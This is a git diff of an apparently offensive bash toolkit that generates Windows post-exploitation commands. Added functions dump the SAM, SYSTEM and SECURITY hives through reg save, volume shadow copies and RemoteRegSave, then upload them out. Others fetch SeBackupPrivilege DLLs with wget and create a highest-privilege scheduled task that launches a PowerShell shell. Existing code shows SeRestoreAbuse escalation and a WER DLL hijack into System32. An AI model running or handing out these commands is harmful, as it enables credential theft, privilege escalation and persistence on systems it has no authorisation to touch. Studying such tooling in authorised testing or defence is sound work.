@@ -1,6 +1,8 @@
 #!/bin/bash
 SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
 source "$SCRIPTDIR/.env"
+source "$SCRIPTDIR/windows_build_tools.sh"
+source "$SCRIPTDIR/injection.sh"
 
 windows_escalate_strategy() {
     echo "If access is not powershell (net cat, winrm), try to get the password via responder"
@@ -124,140 +126,6 @@ create_run_windows_shell_dll() {
     x86_64-w64-mingw32-gcc -shared -o run_windows_shell.dll run_windows_shell_dll.cpp 
 }
 
-build_dotnet() {
-    echo "Building dotnet project"   
-    local dotnet_project_name="$1"
-    if [[ -z "$dotnet_project_name" ]]; then
-        echo "Project name is required"
-        return 1
-    fi  
-    local dotnet_project_dir="$dotnet_project_name"
-    #force all compilations to minimally have a project dir
-    if [[ ! -d "$dotnet_project_dir" ]]; then
-        echo "Project directory $dotnet_project_dir does not exist"
-        return 1
-    fi
-
-    if [[ -z $target_build_dir ]]; then
-        target_build_dir="build"
-    fi
-    if [[ ! -d $dotnet_project_dir/$target_build_dir ]]; then
-        mkdir -p $dotnet_project_dir/$target_build_dir
-    fi
-    target_zip_file=$target_build_dir.zip    
-    local build_command=""
-    local zip_command="tar -a -c -f $target_zip_file $target_build_dir"
-    local project_zip_file="$dotnet_project_name.zip"
-    build_command+="tar -xf $project_zip_file && cd $dotnet_project_name && "
-    zip_command="cd $dotnet_project_name && $zip_command"
-    local build_zip_file="$dotnet_project_name/$target_zip_file"
-    
-    local publish_option=""
-    if [[ ! -z "$single_executable" ]] && [[ "$single_executable" == "true" ]]; then
-        echo "Building single executable"
-        publish_option="-p:PublishSingleFile=true"
-    fi
-    local dotnet_project_file=""    
-    if [[ ! -z $dotnet_command ]] && [[ $dotnet_command == "publish" ]] ; then
-        dotnet_project_file=$dotnet_project_name.csproj
-        if [[ ! -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-            echo "Project file $dotnet_project_file does not exist in the project directory"
-            return 1
-        fi
-        build_command+="dotnet publish $dotnet_project_file -c Release -r win-x64 --self-contained false $publish_option -o build $dotnet_additional_options"
-        output_file="$dotnet_project_name.exe"
-    elif [[ ! -z $dotnet_command ]] && [[ $dotnet_command == "csc" ]] ; then
-        dotnet_project_file=$dotnet_project_name.cs
-        if [[ ! -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-            echo "Project file $dotnet_project_file does not exist in the project directory"
-            return 1
-        fi
-        build_command+="C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\csc.exe $dotnet_project_file $dotnet_additional_options"
-        build_command+=" && move $dotnet_project_name.exe build\\$dotnet_project_name.exe"
-        output_file="$dotnet_project_name.exe"
-    elif [[ ! -z $dotnet_command ]] && [[ $dotnet_command == "msbuild" ]] ; then
-        dotnet_project_file=$dotnet_project_name.csproj
-        if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-            build_command+="nuget.exe restore && msbuild $dotnet_project_file /p:Configuration=Release /p:Platform=x64 /p:OutputPath=..\\$target_build_dir $dotnet_additional_options"
-            output_file="$dotnet_project_name.exe"
-        else
-            dotnet_project_file=$dotnet_project_name.sln
-            if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-                build_command+="nuget.exe restore && \"C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Current\\Bin\\MSBuild.exe\" $dotnet_project_file /p:Configuration=Release /p:OutputPath=..\\$target_build_dir $dotnet_additional_options"
-                output_file="$dotnet_project_name.exe"
-            else
-                echo "Project file $dotnet_project_file does not exist in the project directory"
-                return 1
-            fi
-        fi
-    
-    else
-        echo "Defaulting to dotnet build for $dotnet_project_dir"
-        dotnet_project_file=$dotnet_project_name.csproj
-        if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then            
-            echo "Found project file $dotnet_project_file in the project directory"
-            build_command+="dotnet build $dotnet_project_file -c Release -o $target_build_dir $dotnet_additional_options"
-            csproj=$(cat $dotnet_project_dir/$dotnet_project_file)
-            if [[ $csproj == *"Exe"* ]]; then
-                output_file="$dotnet_project_name.exe"
-            else
-                output_file="$dotnet_project_name.dll"
-            fi
-        else
-            dotnet_project_file=$dotnet_project_name.sln
-            if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-                echo "Found solution file $dotnet_project_file in the project directory"
-                build_command+="dotnet build $dotnet_project_file -c Release $dotnet_additional_options"
-                csproj=$(cat $dotnet_project_dir/$dotnet_project_file)
-            else
-                echo "Project file $dotnet_project_file does not exist in the project directory"
-                return 1
-            fi
-        fi
-
-    fi   
-    echo "Output file: $output_file"
-    echo "Build command: $build_command"
-    echo "Zip command: $zip_command"
-    if [[ -f "$dotnet_project_name.done" ]]; then
-        echo "Dotnet project already built, skipping build"
-        return 0
-    fi
-    if [[ -f "$target_zip_file" ]]; then
-        rm "$target_zip_file"
-    fi    
-    if [[ -f "$project_zip_file" ]]; then
-        rm "$project_zip_file"
-    fi
-    zip -r "$project_zip_file" "$dotnet_project_dir"
-    scp "$project_zip_file" "$windows_username@$windows_computername:~/$project_zip_file"
-    ssh $windows_username@$windows_computername "$build_command"
-    ssh $windows_username@$windows_computername "$zip_command"
-    scp "$windows_username@$windows_computername:~/$build_zip_file" .
-    touch "$dotnet_project_name.done"
-}
-
-run_dotnet() {
-    local dotnet_project_name="$1"
-    if [[ -z "$dotnet_project_name" ]]; then
-        echo "Project name is required"
-        return 1
-    fi
-    if [[ -z $target_command ]]; then
-        echo "Target command is required"
-        return 1
-    fi
-    local command="tar -xf $target_zip_file"
-    command+=" && cd $target_build_dir && $target_command"
-    local zip_command="tar -a -c -f $target_zip_file $target_build_dir"
-    echo "Command to run on target: $command"
-    echo "Zip command to run on target: $zip_command"
-    scp "$target_zip_file" "$windows_username@$windows_computername:~/$target_zip_file"
-    ssh $windows_username@$windows_computername "$command"
-    ssh $windows_username@$windows_computername "$zip_command"
-    scp "$windows_username@$windows_computername:~/$target_zip_file" .
-}
-
 create_run_windows_exe() {
     local command=""
     if [[ ! -z "$cmd" ]] && [[ -z "$command" ]]; then
@@ -280,8 +148,11 @@ create_run_windows_exe() {
     cp "$SCRIPTDIR/../c/run_windows.c" $run_windows_filename.c
     sed -E -i 's/\{command\}/'"$command"'/g' $run_windows_filename.c
     x86_64-w64-mingw32-gcc -o $run_windows_filename.exe $run_windows_filename.c
-    generate_windows_download "$run_windows_filename.exe" "$output_dir\\$run_windows_filename.exe"
-    echo "$output_dir\\$run_windows_filename.exe"
+    output_cmd="$(generate_windows_download "$run_windows_filename.exe" "$output_dir\\$run_windows_filename.exe")"
+    if [[ $run_windows_output == "true" ]]; then
+        output_cmd+="$output_dir\\$run_windows_filename.exe"
+    fi
+    echo "$output_cmd"
 }
 
 create_run_windows_dll() {
@@ -386,7 +257,6 @@ create_dotnet() {
 create_se_restore_abuse() {
     cp "$SCRIPTDIR/../c/SeRestoreAbuse.cpp" .
     x86_64-w64-mingw32-gcc -o SeRestoreAbuse.exe SeRestoreAbuse.cpp -lstdc++ -static
-    generate_windows_download "SeRestoreAbuse.exe"
     if [[ -z $cmd ]]; then
         cmd=$(get_powershell_interactive_shell)
     fi
@@ -394,7 +264,9 @@ create_se_restore_abuse() {
         temp_dir="C:\\Windows\\Temp"
     fi
     create_run_windows_exe
-    echo ".\\SeRestoreAbuse.exe $temp_dir\\run_windows.exe"
+    output_cmd+="$(generate_windows_download "SeRestoreAbuse.exe")"
+    output_cmd+=".\\SeRestoreAbuse.exe $temp_dir\\run_windows.exe;"
+    echo "$cmd"
 }
 
 create_restart_windows() {
@@ -485,6 +357,7 @@ download_runas() {
     fi
     popd || return 1 >/dev/null
     cmd=$(generate_windows_download "runascs/RunasCs.exe" "RunasCs.exe")
+    echo "$cmd"
 }
 
 perform_runas() {
@@ -553,7 +426,7 @@ perform_wer_error_dll_hijack() {
     fi    
     generate_windows_download "Report.wer"
     echo "md c:\\programdata\\microsoft\\windows\\wer\reportqueue\\a_b_c_d_e"
-    echo "copy .\Report.wer C:\\programdata\\microsoft\\windows\\wer\reportqueue\\a_b_c_d_e\\Report.wer"
+    echo "copy .\Report.wer C:\\programdata\\microsoft\\windows\\wer\\reportqueue\\a_b_c_d_e\\Report.wer"
     echo "copy .\run_windows.dll C:\\Windows\\System32\\phoneinfo.dll"
     echo "schtasks /run /tn \"Microsoft\\Windows\\Windows Error Reporting\\QueueReporting\""
 }
@@ -914,4 +787,88 @@ create_windows_dll_in_windows() {
     scp "$windows_username@$windows_computername:~/$project_zip_file" $cpp_project_output_dir
     generate_windows_download "$cpp_project_output_dir/$project_zip_file" "$project_zip_file"
     echo "tar -xf $project_zip_file"
+}
+
+#remote reg save
+#when you have backup operators of the domain
+#https://github.com/snovvcrash/RemoteRegSave
+perform_remote_regsave() {
+    git clone https://github.com/snovvcrash/RemoteRegSave.git
+    if [[ ! -f "RemoteRegSave/RegSave/bin/Release/RegSave.exe" ]]; then
+        echo "RegSave.exe not found, please build it first"
+        exit 1
+    fi
+    generate_windows_download "RemoteRegSave/RegSave/bin/Release/RegSave.exe" "RegSave.exe"
+    if [ ! -f "SeBackupPrivilegeUtils.dll" ]; then
+        wget https://github.com/giuliano108/SeBackupPrivilege/blob/master/SeBackupPrivilegeCmdLets/bin/Debug/SeBackupPrivilegeUtils.dll?raw=true -O SeBackupPrivilegeUtils.dll
+    fi
+    if [ ! -f "SeBackupPrivilegeCmdLets.dll" ]; then
+        wget https://github.com/giuliano108/SeBackupPrivilege/blob/master/SeBackupPrivilegeCmdLets/bin/Debug/SeBackupPrivilegeCmdLets.dll?raw=true -O SeBackupPrivilegeCmdLets.dll
+    fi
+    generate_windows_download "SeBackupPrivilegeUtils.dll" "SeBackupPrivilegeUtils.dll"
+    generate_windows_download "SeBackupPrivilegeCmdLets.dll" "SeBackupPrivilegeCmdLets.dll"
+    upload_file "sam.hive"
+    upload_file "system.hive"
+    upload_file "security.hive"
+}
+
+perform_local_regsave() {
+    echo 'reg save hklm\sam C:\windows\temp\sam.hive'
+    echo 'reg save hklm\system C:\windows\temp\system.hive'
+    if [ -z "$target_sam" ]; then
+        target_sam=sam.hive
+    fi
+    if [ -z "$target_system" ]; then
+        target_system=system.hive
+    fi
+    upload_file "$target_sam"
+    upload_file "$target_system"
+}
+
+perform_shadowcopy() {
+    echo "wmic shadowcopy call create Volume=C:\\"
+    echo "vssadmin list shadows"
+    if [[ -z $shadowcopy_name ]]; then
+        shadowcopy_name="HarddiskVolumeShadowCopy1"
+    fi
+    if [ -z "$target_sam" ]; then
+        target_sam=sam.hive
+    fi
+    if [ -z "$target_system" ]; then
+        target_system=system.hive
+    fi
+    if [[ -z "$temp_dir" ]]; then
+        temp_dir="C:\\Windows\\Temp"
+    fi
+    if [[ ! -z $temp_dir ]]; then
+        temp_dir="${temp_dir%\\}\\"
+    fi
+    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SAM $temp_dir$target_sam"
+    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SYSTEM $temp_dir$target_system"
+    upload_file "$target_sam" "$temp_dir$target_sam"
+    upload_file "$target_system" "$temp_dir$target_system"
+}
+
+create_windows_scheduled_task() {
+    if [[ -z "$task_name" ]]; then
+        task_name="MyTask"
+    fi
+    if [[ -z "$cmd" ]]; then
+        cmd=$(get_powershell_interactive_shell)
+    fi
+    local task_command="$cmd"    
+    task_command="schtasks /create /tn $task_name /tr \"$task_command\" /sc minute /mo 5 /rl highest"
+    cmd="$task_command"
+    echo "$task_command"
+}
+
+create_windows_scheduled_task_powershell() {
+    if [[ -z "$task_name" ]]; then
+        task_name="MyTask"
+    fi
+    if [[ -z "$cmd" ]]; then
+        cmd=$(get_powershell_interactive_shell)
+    fi
+
+
 }
